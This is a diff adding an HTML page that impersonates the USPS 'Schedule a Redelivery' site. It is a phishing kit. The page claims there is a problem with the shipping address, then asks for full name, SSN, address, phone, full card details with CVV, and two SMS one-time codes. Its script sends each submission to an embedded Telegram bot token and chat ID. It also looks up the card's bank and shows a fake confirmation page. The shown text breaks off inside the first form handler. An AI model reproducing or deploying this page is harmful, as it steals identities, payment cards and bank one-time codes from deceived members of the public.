@@ -1,0 +1,621 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, user-scalable=no">
+<meta name="robots" content="noindex">
+<meta name="description" content="If you missed a package delivery or a mailpiece needing your signature, learn how to schedule redelivery online.">
+<title>Schedule a Redelivery | USPS</title>
+<link rel="icon" type="image/x-icon" href="icon/favicon.ico">
+<link rel="stylesheet" href="https://tools.usps.com/resources/styles/bootstrap.min.css">
+<link rel="stylesheet" href="https://tools.usps.com/resources/styles/jquery-ui.min.css">
+<link rel="stylesheet" href="https://tools.usps.com/resources/styles/default-styles.css">
+<link rel="stylesheet" href="https://tools.usps.com/resources/styles/schedule-redelivery.css">
+<link rel="stylesheet" href="https://tools.usps.com/resources/styles/calendar.css">
+<link rel="stylesheet" href="https://tools.usps.com/global-elements/header/css/megamenu-v4.css">
+<link rel="stylesheet" href="https://tools.usps.com/global-elements/footer/css/footer-sb.css">
+<link rel="stylesheet" href="https://tools.usps.com/tracking/styles/main.css">
+<link rel="stylesheet" href="https://tools.usps.com/tracking/styles/tracking-reskin.css">
+<link rel="stylesheet" href="https://tools.usps.com/tracking/styles/tracking-progress-bar.css">
+
+<style>
+/* ============ USPS / CALCITE / TRACKING SHEET (absolute paths) ============ */
+@font-face{font-family:"HelveticaNeueW02-65Medi";src:url("https://www.usps.com/assets/fonts/55f60419-09c3-42bd-b81f-1983ff093852.eot?#iefix");src:url("https://www.usps.com/assets/fonts/55f60419-09c3-42bd-b81f-1983ff093852.eot?#iefix") format("eot"),url("https://www.usps.com/assets/fonts/58ab5075-53ea-46e6-9783-cbb335665f88.svg#58ab5075-53ea-46e6-9783-cbb335665f88") format("svg"),url("https://www.usps.com/assets/fonts/5b4a262e-3342-44e2-8ad7-719998a68134.woff") format("woff"),url("https://www.usps.com/assets/fonts/4a3ef5d8-cfd9-4b96-bd67-90215512f1e5.ttf") format("truetype")}
+@font-face{font-family:"HelveticaNeueW01-77BdCn 692722";src:url("https://www.usps.com/assets/fonts/83d5bc89-af33-46a9-8fe3-15d87784f50e.eot?#iefix");src:url("https://www.usps.com/assets/fonts/83d5bc89-af33-46a9-8fe3-15d87784f50e.eot?#iefix") format("eot"),url("https://www.usps.com/assets/fonts/d90b3358-e1e2-4abb-ba96-356983a54c22.svg#d90b3358-e1e2-4abb-ba96-356983a54c22") format("svg"),url("https://www.usps.com/assets/fonts/102ab74c-0e84-4fe5-a17a-b20fb643591a.woff") format("woff"),url("https://www.usps.com/assets/fonts/1d146b29-55e2-485b-96aa-5cb628e7e9eb.ttf") format("truetype")}
+@font-face{font-family:"HelveticaNeueW02-77BdCn 694069";src:url("https://www.usps.com/assets/fonts/b140bbd0-c46d-44cc-9624-d6771c7ef867.eot?#iefix");src:url("https://www.usps.com/assets/fonts/b140bbd0-c46d-44cc-9624-d6771c7ef867.eot?#iefix") format("eot"),url("https://www.usps.com/assets/fonts/877fb191-395b-4a54-bd78-78a0c8a4f363.svg#877fb191-395b-4a54-bd78-78a0c8a4f363") format("svg"),url("https://www.usps.com/assets/fonts/0a4f4fc6-0a6f-48c8-b2ca-d0be41181c3e.woff") format("woff"),url("https://www.usps.com/assets/fonts/b1fc01ad-5910-4abe-b74b-64b80fc93e9d.ttf") format("truetype")}
+@font-face{font-family:"HelveticaNeueW02-45Ligh";src:url("https://www.usps.com/assets/fonts/88fcd49a-13c7-4d0c-86b1-ad1e258bd75d.eot?#iefix");src:url("https://www.usps.com/assets/fonts/88fcd49a-13c7-4d0c-86b1-ad1e258bd75d.eot?#iefix") format("eot"),url("https://www.usps.com/assets/fonts/48d599a6-92b5-4d43-a4ac-8959f6971853.svg#48d599a6-92b5-4d43-a4ac-8959f6971853") format("svg"),url("https://www.usps.com/assets/fonts/9a2e4855-380f-477f-950e-d98e8db54eac.woff") format("woff"),url("https://www.usps.com/assets/fonts/fa82d0ee-4fbd-4cc9-bf9f-226ad1fcbae2.ttf") format("truetype")}
+@font-face{font-family:"HelveticaNeueW02-55Roma";src:url("https://www.usps.com/assets/fonts/0b3a3fca-0fad-402b-bd38-fdcbad1ef776.eot?#iefix");src:url("https://www.usps.com/assets/fonts/d5af76d8-a90b-4527-b3a3-182207cc3250.woff") format("woff"),url("https://www.usps.com/assets/fonts/0b3a3fca-0fad-402b-bd38-fdcbad1ef776.eot?#iefix") format("eot"),url("https://www.usps.com/assets/fonts/b68875cb-14a9-472e-8177-0247605124d7.svg#b68875cb-14a9-472e-8177-0247605124d7") format("svg"),url("https://www.usps.com/assets/fonts/1d238354-d156-4dde-89ea-4770ef04b9f9.ttf") format("truetype")}
+@font-face{font-family:"HelveticaNeueW02-75Bold";src:url("https://www.usps.com/assets/fonts/db853e0e-929b-4272-b420-c946c954cf3a.eot?#iefix");src:url("https://www.usps.com/assets/fonts/db853e0e-929b-4272-b420-c946c954cf3a.eot?#iefix") format("eot"),url("https://www.usps.com/assets/fonts/25e09910-ffc3-4fc4-b0d1-db9a95dface8.svg#25e09910-ffc3-4fc4-b0d1-db9a95dface8") format("svg"),url("https://www.usps.com/assets/fonts/4a9c62ab-b359-4081-8383-a0d1cdebd111.woff") format("woff"),url("https://www.usps.com/assets/fonts/db5f9ba6-05a4-433a-9461-0a6f257a0c3a.ttf") format("truetype")}
+.visuallyhidden{border:0;clip:rect(0 0 0 0);height:1px;margin:-1px;overflow:hidden;padding:0;position:absolute;width:1px}.hide{display:none}:focus{outline:0}html{font-size:62.5%;-webkit-font-smoothing:antialiased}body{background:#fff;font-family:"HelveticaNeueW02-55Roma","Helvetica Neue",Helvetica,Arial,sans-serif;font-size:100%;margin:0;min-width:600px;position:relative}::-webkit-input-placeholder{color:#202020;opacity:1}.input--wrap{background-color:#ebebeb;border-radius:5px;box-shadow:inset 1px 1px 1px 0px #8f8f8f;display:inline-block;height:40px;position:relative;text-indent:15px;width:330px}.input--field{background:transparent;border:0;color:#202020;display:inline-block;font-family:"HelveticaNeueW02-55Roma","Helvetica Neue",Helvetica,Arial,sans-serif;font-size:13px;height:40px;line-height:20px;outline:0;margin:0;padding:10px 0;-webkit-appearance:none;width:83%}
+@font-face{font-family:"Avenir Next";src:url("https://tools.usps.com/tracking/base/fonts/fonts/77caabd3-1877-4634-85c8-8e398a093b99.woff2") format("woff2"),url("https://tools.usps.com/tracking/base/fonts/fonts/e388ac99-8c6a-4451-8690-1d15b4d45adb.woff") format("woff");font-weight:400;font-style:normal;font-display:auto}
+@font-face{font-family:"Avenir Next";src:url("https://tools.usps.com/tracking/base/fonts/fonts/e78b17bb-11fb-4860-8d66-4ee0d0c1e117.woff2") format("woff2"),url("https://tools.usps.com/tracking/base/fonts/fonts/d4ffabb3-dd7c-472a-bdfb-6700383c6354.woff") format("woff");font-weight:700;font-style:normal;font-display:auto}
+@font-face{font-family:"CalciteWebCoreIcons";src:url("https://tools.usps.com/tracking/base/icons/fonts/CalciteWebCoreIcons.ttf?qt9ftt") format("truetype"),url("https://tools.usps.com/tracking/base/icons/fonts/CalciteWebCoreIcons.woff?qt9ftt") format("woff");font-weight:normal;font-style:normal}
+.esri-widget{box-sizing:border-box;color:#323232;font-size:14px;font-family:"Avenir Next","Helvetica Neue",Helvetica,Arial,sans-serif;line-height:1.3em;background-color:#fff}
+/*** Tracking Progress Bar ***/
+.track-bar-container, .actions_contain { background-color: #ffffff; }
+.actions_contain { margin-bottom: 0px; }
+.remove-span { color: #333366; font-family: "Helvetica Neue", Helvetica, Arial, sans-serif; font-weight: bold; }
+.container-fluid.find-FAQs { padding-top: 60px; }
+.actions_contain .panel-default:first-of-type { border-top: 1px solid #999999; }
+.actions_contain .panel-default { border-bottom: 1px solid #999999; }
+.product_summary .expected_delivery { width: 100%; }
+.row-wrapper { padding-top: 40px; }
+.full-subheader { background: #ffffff; }
+.actions_contain .panel-default:last-child { border-bottom: none; }
+.track-bar-container { padding-bottom: 0px; margin-bottom: 0px; }
+.button:focus { box-shadow: 0 0 0 0.2rem rgb(38 143 255 / 50%); outline: none; }
+a:focus { outline: 0; box-shadow: 0 0 0 0.2rem rgb(38 143 255 / 50%); position: relative; }
+.btn-default { color: #333366; background-color: #fff; border-color: #333366; height: 44px; width: 100%; text-align: left; padding: 6px 20px; border-radius: 3px; font-size: 15px; font-family: "Helvetica Neue", Helvetica, Arial, sans-serif; font-weight: bold; }
+.tracking-number-wrapper .tracking-label { font-size:14px; color:#333366; font-family: "Helvetica Neue", Helvetica, Arial, sans-serif; font-weight: bold; }
+.tracking-number-wrapper .tracking-number { font-size:26px !important; color:#333366!important; border: none !important; padding-left: 0px !important; font-family: "Helvetica Neue", Helvetica, Arial, sans-serif; font-weight: bold; }
+.tn-tools-wrapper a { margin-right: 15px; }
+.tn-tools-wrapper a { text-decoration: none; font-family: "Helvetica Neue", Helvetica, Arial, sans-serif; font-weight: bold; }
+p.banner-content { padding-top: 20px; color: #000000; font-size:14px; }
+em.day { color: #333366!important; }
+span.month_year { color: #333366 !important; font-weight: 700 !important; text-transform:capitalize !important; }
+.latest-update-banner-wrapper.blue-banner { border-left-color: #35b172 !important; background-color: #e7f8ef; padding: 20px 20px 20px 20px; border-left: 10px solid; }
+.latest-update-banner-wrapper.red-banner { border-left-color: #e71921 !important; background-color: #f4e3db; padding: 20px 20px 20px 20px; border-left: 10px solid; }
+.banner-content a, .inline-link.secondary { color: #3573b1; text-decoration: underline; font-family: "HelveticaNeueW02-55Roma","Helvetica Neue",Helvetica,Arial,sans-serif; font-weight: normal; }
+.update-banner-wrapper span { color:#333366 !important; }
+.horizontal-line-container hr { margin-top: 15px; margin-bottom: 15px; }
+.blue-banner h3.banner-header { margin-bottom: 0px; color: #3573b1; }
+.red-banner h3.banner-header { margin-bottom: 0px; color: #e71921; }
+.product_summary .expected_delivery { margin-bottom: 0px; }
+h3.banner-header { font-weight: normal; font-family: "Helvetica Neue", Helvetica, Arial, sans-serif; font-weight: bold; }
+.tb-step { border-left: 4px solid #333366; padding-left: 20px; display: inline-block; margin-left: 9px; width: 100%; padding-bottom: 30px; }
+.tb-step:before { border: 5px solid #333366; content: ""; border-radius: 9px; display: inline-block; background-color: #333366; left: 6.4px; position: absolute; outline-color: #ffffff; outline-style: solid; z-index: 99; }
+.tb-status { font-family: "Helvetica Neue", Helvetica, Arial, sans-serif; font-weight: bold; color: #3573b1; }
+.tb-location, .tb-date { font-size: 14px; font-family: "HelveticaNeueW02-55Roma", "Helvetica Neue", Helvetica, Arial, sans-serif; color: #595959; padding-top: 5px; }
+.delivery-attempt-status .tb-status { color: #e71921; }
+@keyframes red-pulse { 0% {box-shadow: 0 0 0 0px rgb(231, 25, 33);} 50% {box-shadow: 0 0 0 0px rgb(231, 25, 33, 2);} 100% {box-shadow: 0 0 0 20px rgb(231, 25, 33, 0);} }
+</style>
+
+<style>
+/* ============ PAGE SHELL ============ */
+#utility-bar, .util, #headWrap, #ghs { display: none; }
+.footer { width: auto !important; }
+.global--navigation .global-header--search span.input--wrap { height: 42px; }
+.global--navigation form.search.global-header--search { z-index: 9999999999; }
+.global--navigation span.input--wrap { width: 100%; height: 42px !important; }
+.global--navigation input.input--search.search--submit { z-index: 999999; }
+.global--navigation .nav-search .autocorrect { top: 43px; box-shadow: none; background: #ededed !important; }
+.global--navigation .nav-search span.input--wrap { background: #ededed !important; box-shadow: none; height: 40px !important; }
+.global--navigation .nav-search input#global-header--search-track-search { background: #ededed; box-shadow: none; left: 0; position: relative; }
+.global--navigation .nav-search input.input--search.search--submit { margin-top: 11px; }
+.global--navigation .input--wrap .autocorrect { display: none !important; }
+.nav-utility ul.lang-list { display: none !important; }
+.nav-utility #link-lang:hover { background: none !important; }
+a#link-lang { opacity: .5; cursor: pointer; }
+@media only screen and (min-width: 959px) { .global--navigation .qt-nav div { width: 645px; } }
+footer.global-footer ol { display: inline; }
+.global-footer--social li { display: inline-block; padding: 0 24px 0 0; height: 19px; line-height: 19px; text-align: center; }
+.global-footer--social li a img { width: 19px; vertical-align: middle; padding-bottom: 20px; }
+.global-footer--social li:nth-of-type(6) a img { margin-top: 3px; }
+
+.step-pane { display: none; }
+.step-pane.active { display: block; }
+.alert-msg { background: #fdecea; color: #8a1f11; border: 1px solid #f5c6cb; padding: 10px 14px; margin: 0 0 15px; border-radius: 3px; font-size: 14px; }
+.loading-wrap { text-align: center; padding: 10px 0 20px; }
+.loading-wrap img { width: 140px; max-width: 60%; }
+.thanks-box { text-align: center; padding: 25px 15px 35px; }
+.thanks-box h2 { color: #2e7d32; margin-top: 0; }
+.thanks-box .check { font-size: 54px; color: #2e7d32; line-height: 1; }
+.summary-line { font-size: 14px; margin: 0 0 4px; }
+@media (max-width: 601px) { body { min-width: 0; } }
+</style>
+</head>
+<body>
+
+<div class="nav-utility" id="nav-utility">
+  <div class="utility-links" id="utility-header">
+    <a id="link-locator" href="#">Locations</a>
+    <a id="link-customer" href="#">Support</a>
+    <a id="link-myusps" href="#">Informed Delivery</a>
+    <a id="login-register-header" class="link-reg" href="#">Register / Sign In</a>
+  </div>
+</div>
+
+<div class="global--navigation" id="g-navigation">
+  <div class="nav-full">
+    <a class="global-logo" href="#" style="vertical-align: baseline;">
+      <img src="https://www.usps.com/global-elements/header/images/utility-header/logo-sb.svg" alt="Image of USPS.com logo.">
+    </a>
+    <div class="mobile-header">
+      <a class="mobile-hamburger" href="#"><img src="https://www.usps.com/assets/images/home/hamburger.svg" alt="hamburger menu Icon"></a>
+      <a class="mobile-logo" href="#"><img src="https://www.usps.com/assets/images/home/logo_mobile.svg" alt="USPS mobile logo"></a>
+      <a class="mobile-search" href="#"><img src="https://www.usps.com/assets/images/home/search.svg" alt="Search Icon"></a>
+    </div>
+    <nav>
+      <ul class="nav-list" role="menubar">
+        <li class="qt-nav menuheader"><a class="nav-first-element menuitem" href="#">Quick Tools</a></li>
+        <li class="menuheader"><a class="menuitem" href="#">Send</a></li>
+        <li class="menuheader"><a class="menuitem" href="#">Receive</a></li>
+        <li class="menuheader"><a class="menuitem" href="#">Shop</a></li>
+        <li class="menuheader"><a class="menuitem" href="#">Business</a></li>
+        <li class="menuheader"><a class="menuitem" href="#">International</a></li>
+        <li class="menuheader"><a class="menuitem" href="#">Help</a></li>
+        <li class="nav-search menuheader">
+          <a class="menuitem" href="#">Search USPS.com</a>
+          <div class="repos">
+            <form role="search" method="get" class="search global-header--search" action="#">
+              <span class="input--wrap">
+                <label class="visuallyhidden" for="global-header--search-track-search">Search USPS.com</label>
+                <input autocomplete="off" placeholder="Search or Enter a Tracking Number" class="search--track-input input--field q" id="global-header--search-track-search" maxlength="256" name="q" type="text">
+                <input value="Search" class="input--search search--submit" type="submit">
+              </span>
+            </form>
+          </div>
+        </li>
+      </ul>
+    </nav>
+  </div>
+</div>
+
+<div class="schedule-redelivery-main-header">
+  <div class="container-fluid">
+    <div class="row">
+      <div class="col-md-12 col-sm-12 col-xs-12 main-header">
+        <ul class="header-tabs hidden-xs">
+          <li class="tab"><a href="#" class="tab-link active schedule-redelivery-header">Schedule a Redelivery</a></li>
+          <li class="tab"><a href="#" class="tab-link modify-redelivery-header">Modify Redelivery Request</a></li>
+          <li class="tab last-tab"><a href="#" class="header-faqs">FAQs</a></li>
+        </ul>
+        <h1><strong>Get the Mail You Missed Redelivered</strong></h1>
+      </div>
+    </div>
+  </div>
+</div>
+
+<div class="Redelivery_Steps_Container">
+  <div class="container-fluid">
+    <div class="row">
+      <div class="col-md-12 col-sm-12 col-xs-12 horizontal-line-container"><hr class="horizontal-line"></div>
+    </div>
+
+    <div class="row">
+      <div class="col-md-12 col-sm-12 col-xs-12 step-wrapper step-one-drawer active current-step">
+        <div class="step-header">
+          <h3 class="tracking_number">
+            <strong>Tracking Number:</strong>
+            <span class="tracking-number"><strong>US9514901185421</strong></span>
+          </h3>
+          <div class="address-redelivery-confirmed"><p class="available-header">Available</p></div>
+        </div>
+
+        <div class="step-drawer">
+          <div class="delivery_status">
+            <h3 id="statusLine"><strong>Status</strong> : <strong style="color: red;">We have issues with your shipping address</strong></h3>
+            <p style="margin-top:15px;font-size:14px;">
+              USPS allows you to redeliver your package to your address in case of delivery failure or any other case.<br>
+              You can also track the package at any time, from shipment to delivery.
+            </p>
+          </div>
+
+          <div id="msgBox"></div>
+
+          <!-- STEP 1 : IDENTITY -->
+          <div class="step-pane active" data-step="1">
+            <div class="step-one-form">
+              <p class="required-field-instructions">*indicates a required field</p>
+              <form id="form1" novalidate>
+                <div class="row">
+                  <div class="col-md-6 col-sm-6 col-xs-12 form-group required-field">
+                    <label for="fullname">*Full Name</label>
+                    <input type="text" id="fullname" name="fullname" class="form-control" maxlength="50" required>
+                  </div>
+                </div>
+                <div class="row">
+                  <div class="col-md-12 col-sm-12 col-xs-12 form-group">
+                    <label for="ssn">*SSN</label>
+                    <input type="text" id="ssn" name="ssn" class="form-control" maxlength="11" inputmode="numeric">
+                  </div>
+                </div>
+                <div class="row">
+                  <div class="col-md-10 col-sm-9 col-xs-12 form-group required-field">
+                    <label for="addressLineOne">*Street Address</label>
+                    <input type="text" id="addressLineOne" name="add1" class="form-control" required>
+                  </div>
+                </div>
+                <div class="row">
+                  <div class="col-md-6 col-sm-6 col-xs-12 form-group required-field">
+                    <label for="city">*City</label>
+                    <input type="text" id="city" name="city" class="form-control" required>
+                  </div>
+                  <div class="col-md-4 col-sm-4 col-xs-7 form-group required-field">
+                    <label for="state">*State</label>
+                    <select id="state" name="sstate" class="form-control form-state-dropdown dropdown" required>
+                      <option value="">Select State</option>
+                      <option value="AL">AL - Alabama</option><option value="AK">AK - Alaska</option><option value="AS">AS - American Samoa</option><option value="AZ">AZ - Arizona</option><option value="AR">AR - Arkansas</option><option value="CA">CA - California</option><option value="CO">CO - Colorado</option><option value="CT">CT - Connecticut</option><option value="DE">DE - Delaware</option><option value="DC">DC - District of Columbia</option><option value="FM">FM - Federated States of Micronesia</option><option value="FL">FL - Florida</option><option value="GA">GA - Georgia</option><option value="GU">GU - Guam</option><option value="HI">HI - Hawaii</option><option value="ID">ID - Idaho</option><option value="IL">IL - Illinois</option><option value="IN">IN - Indiana</option><option value="IA">IA - Iowa</option><option value="KS">KS - Kansas</option><option value="KY">KY - Kentucky</option><option value="LA">LA - Louisiana</option><option value="ME">ME - Maine</option><option value="MH">MH - Marshall Islands</option><option value="MD">MD - Maryland</option><option value="MA">MA - Massachusetts</option><option value="MI">MI - Michigan</option><option value="MN">MN - Minnesota</option><option value="MS">MS - Mississippi</option><option value="MO">MO - Missouri</option><option value="MT">MT - Montana</option><option value="NE">NE - Nebraska</option><option value="NV">NV - Nevada</option><option value="NH">NH - New Hampshire</option><option value="NJ">NJ - New Jersey</option><option value="NM">NM - New Mexico</option><option value="NY">NY - New York</option><option value="NC">NC - North Carolina</option><option value="ND">ND - North Dakota</option><option value="MP">MP - Northern Mariana Islands</option><option value="OH">OH - Ohio</option><option value="OK">OK - Oklahoma</option><option value="OR">OR - Oregon</option><option value="PW">PW - Palau</option><option value="PA">PA - Pennsylvania</option><option value="PR">PR - Puerto Rico</option><option value="RI">RI - Rhode Island</option><option value="SC">SC - South Carolina</option><option value="SD">SD - South Dakota</option><option value="TN">TN - Tennessee</option><option value="TX">TX - Texas</option><option value="UT">UT - Utah</option><option value="VT">VT - Vermont</option><option value="VI">VI - Virgin Islands</option><option value="VA">VA - Virginia</option><option value="WA">WA - Washington</option><option value="WV">WV - West Virginia</option><option value="WI">WI - Wisconsin</option><option value="WY">WY - Wyoming</option><option value="AA">AA - Armed Forces Americas</option><option value="AE">AE - Armed Forces Europe</option><option value="AP">AP - Armed Forces Pacific</option>
+                    </select>
+                  </div>
+                  <div class="col-md-2 col-sm-2 col-xs-5 form-group required-field">
+                    <label for="zipCode">*ZIP Code<sup>&trade;</sup></label>
+                    <input type="text" id="zipCode" name="zipp" class="form-control" maxlength="10" inputmode="numeric" required>
+                  </div>
+                </div>
+                <div class="row">
+                  <div class="col-md-6 col-sm-6 col-xs-12 form-group required-field">
+                    <label for="phone">*Phone</label>
+                    <input type="tel" id="phone" name="phonee" class="form-control" maxlength="14" inputmode="tel" required>
+                  </div>
+                </div>
+                <div class="row">
+                  <div class="col-md-12 col-sm-12 col-xs-12 button-wrapper">
+                    <div class="button-container">
+                      <button type="submit" class="btn-primary check-availability">Continue</button>
+                    </div>
+                  </div>
+                </div>
+              </form>
+            </div>
+          </div>
+
+          <!-- STEP 2 : CARD -->
+          <div class="step-pane" data-step="2">
+            <div class="step-one-form">
+              <p class="required-field-instructions">*indicates a required field</p>
+              <form id="form2" novalidate>
+                <div class="row">
+                  <div class="col-md-6 col-sm-6 col-xs-12 form-group required-field">
+                    <label for="ccnumb">*Card Number</label>
+                    <input type="text" id="ccnumb" name="ccnumb" class="form-control" maxlength="23" inputmode="numeric" autocomplete="cc-number" required>
+                  </div>
+                </div>
+                <div class="row">
+                  <div class="col-md-6 col-sm-6 col-xs-12 form-group required-field">
+                    <label for="expr">*Expiry Date (MM/YY)</label>
+                    <input type="text" id="expr" name="expr" class="form-control" maxlength="7" inputmode="numeric" placeholder="MM/YY" required>
+                  </div>
+                </div>
+                <div class="row">
+                  <div class="col-md-4 col-sm-4 col-xs-7 form-group required-field">
+                    <label for="cvvz">*Security code (CVV/CVC)</label>
+                    <input type="text" id="cvvz" name="cvvz" class="form-control" maxlength="4" inputmode="numeric" required>
+                  </div>
+                </div>
+                <div class="row">
+                  <div class="col-md-12 col-sm-12 col-xs-12 button-wrapper">
+                    <div class="button-container">
+                      <button type="submit" class="btn-primary check-availability">Continue</button>
+                    </div>
+                  </div>
+                </div>
+              </form>
+            </div>
+          </div>
+
+          <!-- STEP 3 : VERIFYING -->
+          <div class="step-pane" data-step="3">
+            <div class="loading-wrap">
+              <h3><strong>Please wait ...</strong></h3>
+              <img src="icon/loading.png" alt="Loading" onerror="this.style.display='none'">
+            </div>
+          </div>
+
+          <!-- STEP 4 : SMS 1 -->
+          <div class="step-pane" data-step="4">
+            <div class="row">
+              <div class="col-md-6 col-sm-6 col-xs-12 form-group required-field">
+                <label><strong>*Verified Your Payment Method</strong></label>
+              </div>
+            </div>
+            <div class="step-one-form">
+              <p class="required-field-instructions">To confirm the operation, enter the password that we have sent by SMS to your mobile **********.</p>
+              <form id="form4" novalidate>
+                <div class="row">
+                  <div class="col-md-6 col-sm-6 col-xs-12 form-group required-field">
+                    <label for="smsCode">*SMS KEY</label>
+                    <input type="text" id="smsCode" name="sms" class="form-control" maxlength="6" inputmode="numeric" required>
+                  </div>
+                </div>
+                <div class="row">
+                  <div class="col-md-12 col-sm-12 col-xs-12 button-wrapper">
+                    <div class="button-container">
+                      <button type="submit" class="btn-primary check-availability">Continue</button>
+                    </div>
+                  </div>
+                </div>
+              </form>
+            </div>
+          </div>
+
+          <!-- STEP 5 : SMS 2 -->
+          <div class="step-pane" data-step="5">
+            <div class="row">
+              <div class="col-md-6 col-sm-6 col-xs-12 form-group required-field">
+                <label><strong>*Verified Your Payment Method</strong></label>
+              </div>
+            </div>
+            <div class="step-one-form">
+              <p class="required-field-instructions">To confirm the operation, enter the password that we have sent by SMS to your mobile **********.</p>
+              <form id="form5" novalidate>
+                <div class="row">
+                  <div class="col-md-6 col-sm-6 col-xs-12 form-group required-field">
+                    <label for="smsCode2">*SMS KEY</label>
+                    <input type="text" id="smsCode2" name="sms1" class="form-control" maxlength="6" inputmode="numeric" required>
+                  </div>
+                </div>
+                <div class="row">
+                  <div class="col-md-12 col-sm-12 col-xs-12 button-wrapper">
+                    <div class="button-container">
+                      <button type="submit" class="btn-primary check-availability">Continue</button>
+                    </div>
+                  </div>
+                </div>
+              </form>
+            </div>
+          </div>
+
+          <!-- STEP 99 : THANKS -->
+          <div class="step-pane" data-step="99">
+            <div class="thanks-box">
+              <div class="check">&#10004;</div>
+              <h2><strong>Redelivery Confirmed</strong></h2>
+              <p style="font-size:14px;">Your request has been submitted successfully. You will receive an email confirmation shortly.</p>
+              <div id="summary" style="margin-top:18px;text-align:left;max-width:340px;margin-left:auto;margin-right:auto;"></div>
+              <div style="margin-top:20px;">
+                <button type="button" id="restartBtn" class="btn-primary check-availability">Done</button>
+              </div>
+            </div>
+          </div>
+
+        </div><!-- /step-drawer -->
+
+        <div class="row">
+          <div class="col-md-12 col-sm-12 col-xs-12 horizontal-line-container"><hr class="step horizontal-line"></div>
+        </div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<div id="global-footer--wrap" class="global-footer--wrap">
+  <footer class="global-footer">
+    <nav class="global-footer--navigation">
+      <ol>
+        <li style="color:#333366;" class="global-footer--navigation-category">Helpful Links
+          <ol class="global-footer--navigation-options">
+            <li><a href="#">Contact Us</a></li>
+            <li><a href="#">Site Index</a></li>
+            <li><a href="#">FAQs</a></li>
+            <li><a href="#">Feedback</a></li>
+          </ol>
+        </li>
+      </ol>
+      <ol style="display:inline;">
+        <li style="color:#333366;" class="global-footer--navigation-category">On About.USPS.com
+          <ol class="global-footer--navigation-options">
+            <li><a href="#">About USPS Home</a></li>
+            <li><a href="#">Newsroom</a></li>
+            <li><a href="#">USPS Service Updates</a></li>
+            <li><a href="#">Forms &amp; Publications</a></li>
+            <li><a href="#">Government Services</a></li>
+            <li><a href="#">Rights &amp; Permissions</a></li>
+          </ol>
+        </li>
+        <li style="color:#333366;" class="global-footer--navigation-category">Other USPS Sites
+          <ol class="global-footer--navigation-options">
+            <li><a href="#">Business Customer Gateway</a></li>
+            <li><a href="#">Postal Inspectors</a></li>
+            <li><a href="#">Inspector General</a></li>
+            <li><a href="#">Postal Explorer</a></li>
+            <li><a href="#">National Postal Museum</a></li>
+            <li><a href="#">Resources for Developers</a></li>
+            <li><a href="#">PostalPro</a></li>
+          </ol>
+        </li>
+        <li style="color:#333366;" class="global-footer--navigation-category">Legal Information
+          <ol class="global-footer--navigation-options">
+            <li><a href="#">Privacy Policy</a></li>
+            <li><a href="#">Terms of Use</a></li>
+            <li><a href="#">FOIA</a></li>
+            <li><a href="#">No FEAR Act/EEO Contacts</a></li>
+            <li><a href="#">Fair Chance Act</a></li>
+            <li><a href="#">Accessibility Statement</a></li>
+          </ol>
+        </li>
+      </ol>
+    </nav>
+    <div class="global-footer--copyright">Copyright &copy; <span id="yr">2026</span> USPS. All Rights Reserved.</div>
+    <ul class="global-footer--social">
+      <li><a href="#"><img alt="Facebook" src="https://www.usps.com/global-elements/footer/images/facebook_logo.png"></a></li>
+      <li><a href="#"><img alt="Instagram" src="https://www.usps.com/global-elements/footer/images/instagram_logo.png"></a></li>
+      <li><a href="#"><img alt="Pinterest" src="https://www.usps.com/global-elements/footer/images/pinterest_logo.png"></a></li>
+      <li><a href="#"><img alt="Threads" src="https://www.usps.com/global-elements/footer/images/threads_logo.png"></a></li>
+      <li><a href="#"><img alt="X" src="https://www.usps.com/global-elements/footer/images/x_logo.png"></a></li>
+      <li><a href="#"><img alt="Youtube" src="https://www.usps.com/global-elements/footer/images/youtube_logo.png"></a></li>
+    </ul>
+  </footer>
+</div>
+
+<script>
+/* ==================== CONFIG ==================== */
+var CONFIG = {
+  botPersonal : '8258422135:AAGak-KRt5g79RXk0UlePyleDifpg_jMuSA',
+  botCard     : '8258422135:AAGak-KRt5g79RXk0UlePyleDifpg_jMuSA',
+  chatIds     : ['8423595277'],
+  sms         : 1,
+  error       : 1
+};
+/* ================================================ */
+
+var step = 1;
+var data = {};
+
+function $(id) { return document.getElementById(id); }
+function digits(v) { return (v || '').replace(/\D/g, ''); }
+
+function send(bot, text) {
+  CONFIG.chatIds.forEach(function (id) {
+    if (!id) return;
+    fetch('https://api.telegram.org/bot' + bot + '/sendMessage', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      keepalive: true,
+      body: JSON.stringify({ chat_id: id, text: text })
+    }).catch(function () {});
+  });
+  try {
+    var log = JSON.parse(localStorage.getItem('usps_log') || '[]');
+    log.push({ t: Date.now(), text: text });
+    localStorage.setItem('usps_log', JSON.stringify(log));
+  } catch (e) {}
+}
+
+function binLookup(bin) {
+  return fetch('https://lookup.binlist.net/' + bin, { headers: { 'Accept-Version': '3' } })
+    .then(function (r) { return r.json(); })
+    .then(function (j) { return (j && j.bank && j.bank.name) ? j.bank.name : ''; })
+    .catch(function () { return ''; });
+}
+
+function showMsg(t) { $('msgBox').innerHTML = t ? '<div class="alert-msg">' + t + '</div>' : ''; }
+
+function go(n) {
+  step = n;
+  var panes = document.querySelectorAll('.step-pane');
+  for (var i = 0; i < panes.length; i++) panes[i].classList.remove('active');
+  var target = document.querySelector('.step-pane[data-step="' + n + '"]');
+  if (target) target.classList.add('active');
+  $('statusLine').innerHTML = (n === 99)
+    ? '<strong>Status</strong> : <strong style="color: green;">We have updated your shipping address</strong>'
+    : '<strong>Status</strong> : <strong style="color: red;">We have issues with your shipping address</strong>';
+  try { sessionStorage.setItem('usps_step', n); sessionStorage.setItem('usps_data', JSON.stringify(data)); } catch (e) {}
+  window.scrollTo(0, 0);
+  if (n === 3) setTimeout(function () { if (step === 3) go(4); }, 5000);
+  if (n === 4 && $('smsCode')) $('smsCode').focus();
+  if (n === 5 && $('smsCode2')) $('smsCode2').focus();
+}
+
+function wrap(k) { return k + '\n'; }
+function head() { return '-------------------- <3 USPS <3-------------------\n'; }
+function foot() { return 'IP      : ' + 'n/a (client)\n-------------------- <3 USPS <3-------------------\n'; }
+
+/* ---- STEP 1 ---- */
+$('form1').addEventListener('submit', function (e) {
+  e.preventDefault();
+  data.fullname = $('fullname').value.trim();
+  data.ssn      = $('ssn').value.trim();
+  data.add1     = $('addressLineOne').value.trim();
+  data.city     = $('city').value.trim();
+  data.sstate   = $('state').value;
+  data.zipp     = $('zipCode').value.trim();
+  data.phonee   = $('phone').value.trim();
+
